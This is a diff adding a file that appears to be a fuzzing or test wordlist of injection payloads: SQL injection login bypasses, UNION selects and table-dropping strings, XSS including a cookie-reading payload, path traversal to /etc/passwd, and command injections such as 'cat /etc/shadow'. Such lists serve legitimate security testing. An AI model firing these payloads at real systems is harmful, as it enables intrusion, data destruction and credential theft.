@@ -1,0 +1,59 @@
+' OR 1=1 --
+" OR 1=1 --
+admin' --
+admin' #
+' OR '1'='1
+' OR TRUE --
+' OR 1=1 LIMIT 1 --
+' UNION SELECT NULL, NULL --
+' UNION SELECT 1, 'admin', 'password' --
+'); DROP TABLE books; --
+'; EXEC sp_msforeachtable 'DROP TABLE ?'; --
+<script>alert('XSS')</script>
+<img src=x onerror=alert(1)>
+<svg/onload=alert(document.cookie)>
+../../etc/passwd
+../../../windows/win.ini
+/api/v1/debug
+/api/v1/config
+{"isAdmin": true}
+{"role": "admin"}
+{"id": 1, "status": "active"}
+; whoami
+| ls -la
+&& cat /etc/shadow
+`id`
+' OR '1'='1' /*
+' OR '1'='1' #
+' OR '1'='1' --
+' OR 1=1/*
+' OR 1=1#
+' OR 1=1--
+' OR 1=1--+
+' OR 1=1-
+' OR 1=1;
+' OR 1=1 %00
+' OR 1=1 %11
+admin'--
+admin' #
+admin'/*
+admin' or '1'='1
+admin' or '1'='1'--
+admin' or '1'='1'#
+admin' or '1'='1'/*
+admin'or 1=1--
+admin'or 1=1#
+admin'or 1=1/*
+admin' or 1=1--
+admin' or 1=1#
+admin' or 1=1/*
+1' or '1'='1
+1' or '1'='1'--
+1' or '1'='1'#
+1' or '1'='1'/*
+1' or 1=1--
+1' or 1=1#
+1' or 1=1/*
+1'or 1=1--
+1'or 1=1#
+1'or 1=1/*
